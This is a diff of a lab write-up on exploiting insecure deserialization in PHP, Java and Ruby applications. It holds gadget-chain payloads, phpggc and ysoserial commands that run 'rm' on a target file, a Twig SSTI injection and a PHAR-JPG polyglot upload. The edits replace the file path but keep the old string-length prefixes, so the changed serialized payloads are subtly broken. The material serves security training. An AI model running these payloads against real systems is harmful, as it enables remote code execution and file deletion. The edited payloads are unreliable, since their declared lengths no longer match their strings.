@@ -144,7 +144,7 @@ Re-encode in base64 and replace the session cookie. The server compares `access_
 Some vulnerabilities arise not from magic methods in gadget chains, but from the application's own logic operating on deserialized properties. If an account-deletion routine reads `$user->image_location` and passes it to `unlink()`, an attacker can point that path at an arbitrary file:
 
 ```php
-O:4:"User":1:{s:14:"image_location";s:23:"/home/carlos/morale.txt";}
+O:4:"User":1:{s:14:"image_location";s:23:"<WORKDIR>/morale.txt";}
 ```
 
 Triggering account deletion then deletes the targeted file instead of a profile picture. Attack surface includes any property that feeds into file operations, SQL queries, or network calls on deserialization or subsequent object use.
@@ -186,7 +186,7 @@ If the secret key is leaked (e.g., via `/cgi-bin/phpinfo.php` exposing a `SECRET
 
 1. Leak the `SECRET_KEY` from `/cgi-bin/phpinfo.php` or equivalent debug endpoint.
 2. Trigger a signature verification error (modify any byte of the cookie) to reveal the framework version (e.g., `Symfony 4.3.6`) in the error response.
-3. Generate a gadget chain: `phpggc Symfony/RCE7 system 'rm /home/carlos/morale.txt' | base64`
+3. Generate a gadget chain: `phpggc Symfony/RCE7 system 'rm <WORKDIR>/morale.txt' | base64`
 4. Re-sign the payload with the leaked key:
 
 ```php
@@ -377,7 +377,7 @@ wa1 = Net::WriteAdapter.new(Kernel, :system)
 
 rs = Gem::RequestSet.allocate
 rs.instance_variable_set('@sets', wa1)
-rs.instance_variable_set('@git_set', "rm /home/carlos/morale.txt")
+rs.instance_variable_set('@git_set', "rm <WORKDIR>/morale.txt")
 
 wa2 = Net::WriteAdapter.new(rs, :resolve)
 
@@ -433,10 +433,10 @@ When inspecting source via the tilde backup trick (`customtemplate.php~`), map t
 - `CustomTemplate->__wakeup()` creates a `Product` using `$this->default_desc_type` and `$this->desc`
 - `DefaultMap->__get($name)` is triggered when a non-existent attribute is read — calls `call_user_func($this->callback, $name)`
 
-Chain: set `desc` to a `DefaultMap` instance with `callback = "exec"` and `default_desc_type` to the command. When deserialized, `__wakeup` tries to read `default_desc_type` from the `DefaultMap`, triggering `__get`, which calls `exec("rm /home/carlos/morale.txt")`.
+Chain: set `desc` to a `DefaultMap` instance with `callback = "exec"` and `default_desc_type` to the command. When deserialized, `__wakeup` tries to read `default_desc_type` from the `DefaultMap`, triggering `__get`, which calls `exec("rm <WORKDIR>/morale.txt")`.
 
 ```
-O:14:"CustomTemplate":2:{s:17:"default_desc_type";s:26:"rm /home/carlos/morale.txt";s:4:"desc";O:10:"DefaultMap":1:{s:8:"callback";s:4:"exec";}}
+O:14:"CustomTemplate":2:{s:17:"default_desc_type";s:26:"rm <WORKDIR>/morale.txt";s:4:"desc";O:10:"DefaultMap":1:{s:8:"callback";s:4:"exec";}}
 ```
 
 Base64+URL-encode and inject as the session cookie.
@@ -448,7 +448,7 @@ PHAR files embed serialized PHP metadata. File-system functions (`file_exists()`
 Attack chain:
 1. Discover PHP source files via tilde trick on `CustomTemplate.php~` and `Blog.php~`
 2. Map gadget chain: `CustomTemplate->__destruct()` → `file_exists(lockFilePath())` → `Blog->__wakeup()` → `Twig_Environment` renders `$this->desc` as a template (SSTI sink)
-3. Build SSTI payload in Twig: `{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("rm /home/carlos/morale.txt")}}`
+3. Build SSTI payload in Twig: `{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("rm <WORKDIR>/morale.txt")}}`
 4. Craft PHAR-JPG polyglot using `phar-jpg-polyglot` (`github.com/kunte0/phar-jpg-polyglot`):
 
 ```bash
@@ -461,7 +461,7 @@ php -c php.ini phar_jpg_polyglot.php
 
 Serialized structure embedded in the PHAR metadata:
 ```
-O:14:"CustomTemplate":1:{s:18:"template_file_path";O:4:"Blog":2:{s:4:"user";s:4:"user";s:4:"desc";s:106:"{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("rm /home/carlos/morale.txt")}}"}}
+O:14:"CustomTemplate":1:{s:18:"template_file_path";O:4:"Blog":2:{s:4:"user";s:4:"user";s:4:"desc";s:106:"{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("rm <WORKDIR>/morale.txt")}}"}}
 ```
 
 5. Upload `out.jpg` via the avatar upload form
@@ -640,10 +640,10 @@ Cookie contains `O:4:"User":2:{s:8:"username";s:6:"wiener";s:12:"access_token";s
 
 ### Lab 3 — Using application functionality to exploit insecure deserialization (Practitioner)
 
-Account-deletion handler reads `$user->image_location` and calls `unlink()` on it. Craft payload pointing `image_location` at `/home/carlos/morale.txt`, inject into cookie, then trigger account deletion to delete the target file.
+Account-deletion handler reads `$user->image_location` and calls `unlink()` on it. Craft payload pointing `image_location` at `<WORKDIR>/morale.txt`, inject into cookie, then trigger account deletion to delete the target file.
 
 ```php
-O:4:"User":1:{s:14:"image_location";s:23:"/home/carlos/morale.txt";}
+O:4:"User":1:{s:14:"image_location";s:23:"<WORKDIR>/morale.txt";}
 ```
 
 ### Lab 4 — Arbitrary object injection in PHP (Practitioner)
@@ -651,7 +651,7 @@ O:4:"User":1:{s:14:"image_location";s:23:"/home/carlos/morale.txt";}
 Source code recovery: append `~` to PHP filenames (`/lib/CustomTemplate.php~`) to retrieve vi backup files. `CustomTemplate->__destruct()` calls `unlink($this->lock_file_path)`. Inject a `CustomTemplate` object with `lock_file_path` set to target file — deserialization triggers `__destruct` on object destruction even if the page returns 500.
 
 ```
-O:14:"CustomTemplate":1:{s:14:"lock_file_path";s:23:"/home/carlos/morale.txt";}
+O:14:"CustomTemplate":1:{s:14:"lock_file_path";s:23:"<WORKDIR>/morale.txt";}
 ```
 
 ### Lab 5 — Exploiting Java deserialization with Apache Commons (Practitioner)
@@ -659,14 +659,14 @@ O:14:"CustomTemplate":1:{s:14:"lock_file_path";s:23:"/home/carlos/morale.txt";}
 Cookie starts with `rO0` (Java serialized). Generate payload with ysoserial CommonsCollections4, URL-encode key characters, inject as cookie. For Java 16+: use `--add-opens` flags (see ysoserial section above) or use Java 14.
 
 ```bash
-java -jar ysoserial-all.jar CommonsCollections4 'rm /home/carlos/morale.txt' | base64
+java -jar ysoserial-all.jar CommonsCollections4 'rm <WORKDIR>/morale.txt' | base64
 ```
 
 ### Lab 6 — Exploiting PHP deserialization with a pre-built gadget chain (Practitioner)
 
 1. Find `SECRET_KEY` in `/cgi-bin/phpinfo.php` environment variables.
 2. Corrupt cookie signature to trigger error revealing framework: `Symfony 4.3.6`.
-3. Generate payload: `phpggc Symfony/RCE7 system 'rm /home/carlos/morale.txt' | base64`
+3. Generate payload: `phpggc Symfony/RCE7 system 'rm <WORKDIR>/morale.txt' | base64`
 4. Re-sign with PHP HMAC script (see HMAC-signed cookie workflow above).
 5. Inject signed cookie.
 
@@ -683,7 +683,7 @@ HTML comment reveals `/backup/` containing `AccessTokenUser.java` and `ProductTe
 Source via tilde trick on backup PHP files. Chain: `CustomTemplate->__wakeup()` → `Product` constructor reads `default_desc_type` from `DefaultMap` object → `DefaultMap->__get()` triggers → `call_user_func($callback, $name)`. Set `callback = "exec"` and `default_desc_type` = command.
 
 ```
-O:14:"CustomTemplate":2:{s:17:"default_desc_type";s:26:"rm /home/carlos/morale.txt";s:4:"desc";O:10:"DefaultMap":1:{s:8:"callback";s:4:"exec";}}
+O:14:"CustomTemplate":2:{s:17:"default_desc_type";s:26:"rm <WORKDIR>/morale.txt";s:4:"desc";O:10:"DefaultMap":1:{s:8:"callback";s:4:"exec";}}
 ```
 
 ### Lab 10 — Using PHAR deserialization to deploy a custom gadget chain (Expert)
